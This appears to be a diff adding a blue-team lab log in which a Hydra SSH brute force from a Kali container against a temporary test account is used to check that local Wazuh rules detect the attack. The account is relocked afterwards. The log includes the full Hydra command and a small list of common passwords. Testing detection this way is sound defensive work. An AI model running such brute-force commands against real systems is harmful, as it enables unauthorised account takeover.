@@ -1,0 +1,23 @@
+jihad-grfics@vm-grfics:~/grfics-blueteam$ # T2 - Force brute SSH depuis Kali sur le compte de TEST sshtest (mot de passe temporaire aleatoire, reverrouille apres)
+jihad-grfics@vm-grfics:~/grfics-blueteam$ PW="T2-$(openssl rand -hex 4)"; docker exec router bash -c "echo sshtest:$PW | chpasswd" && echo "mot de passe temporaire pose"
+mot de passe temporaire pose
+jihad-grfics@vm-grfics:~/grfics-blueteam$ docker exec kali bash -c "printf \"azerty
+admin
+123456
+password
+sshtest
+root
+$PW
+\" > /tmp/t2.txt"
+jihad-grfics@vm-grfics:~/grfics-blueteam$ tests/run_test.sh kali hydra -l sshtest -P /tmp/t2.txt -t 1 -f -I ssh://192.168.90.200 2>&1 | grep -vE "^\s*$|Hydra \(|DATA|WARNING|^\s+[0-9]+ +[0-9:]+ +\[1:"
+>>> [10:30:34] kali : hydra -l sshtest -P /tmp/t2.txt -t 1 -f -I ssh://192.168.90.200
+    Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+    [22][ssh] host: 192.168.90.200   misc: (null)   login: sshtest   password: <redacted>
+    [STATUS] attack finished for 192.168.90.200 (valid pair found)
+    1 of 1 target successfully completed, 1 valid password found
+>>> Suricata (routeur, fast.log) :
+>>> Wazuh (manager, alerts.json, regles locales) :
+      1     10:30:54  regle 100100  niveau 10  SSH: repeated authentication failures from 192.168.90.6
+      1     10:31:08  regle 100102  niveau 15  SSH: successful login after brute force from 192.168.90.6 (user sshtest)
+jihad-grfics@vm-grfics:~/grfics-blueteam$ docker exec router passwd -l sshtest
+passwd: password changed.
